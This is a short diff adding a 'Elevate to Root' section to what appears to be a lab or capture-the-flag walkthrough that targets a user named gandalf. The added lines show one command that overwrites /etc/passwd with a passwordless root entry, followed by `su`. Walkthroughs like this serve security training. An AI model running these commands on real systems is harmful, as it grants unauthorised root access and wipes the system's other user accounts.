@@ -30,5 +30,8 @@
 * USERNAME: `set USERNAME gandalf`
 * PASSWORD: `set PASSWORD PASSWORD_FOR_GANDALF`
 
-
+#### Elevate to Root:
+* Once foothold is gained, use these commands to elevate to root
+  * `echo root::0:0:root:/root:/bin/bash > /etc/passwd`
+  * `su`
 
